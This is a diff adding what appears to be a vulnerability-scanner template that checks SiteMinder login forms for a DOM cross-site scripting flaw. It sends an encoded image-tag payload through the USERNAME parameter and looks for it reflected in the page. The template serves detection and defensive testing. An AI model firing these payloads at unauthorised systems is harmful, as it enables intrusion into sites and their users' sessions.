@@ -1,0 +1,32 @@
+id: siteminder-dom-xss
+info:
+  name: SiteMinder - DOM Cross-Site Scripting
+  severity: high
+  tags:
+  - dom
+  - xss
+  - siteminder
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/siteminderagent/forms/smpwservices.fcc?USERNAME=\u003cimg\u0020src\u003dx\u0020onerror\u003d\u0022confirm(document.domain)\u0022\u003e&SMAUTHREASON=7'
+  - '{{BaseURL}}/siteminderagent/forms/smaceauth.fcc?USERNAME=\u003cimg\u0020src\u003dx\u0020onerror\u003d\u0022confirm(document.domain)\u0022\u003e&SMAUTHREASON=7'
+  - '{{BaseURL}}/siteminderagent/forms/smpwservices.fcc?USERNAME=\u003cimg\u0020src\u003dx\u0020onerror\u003d\u0022confirm\u0028document.domain\u0029\u0022\u003e&SMAUTHREASON=7'
+  - '{{BaseURL}}/siteminderagent/forms/smaceauth.fcc?USERNAME=\u003cimg\u0020src\u003dx\u0020onerror\u003d\u0022confirm\u0028document.domain\u0029\u0022\u003e&SMAUTHREASON=7'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - \u003d\u0022confirm(document.domain)\u0022\u003e</B> you cannot access your
+    - \u003d\u0022confirm\u0028document.domain\u0029\u0022\u003e</B> you cannot access your
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
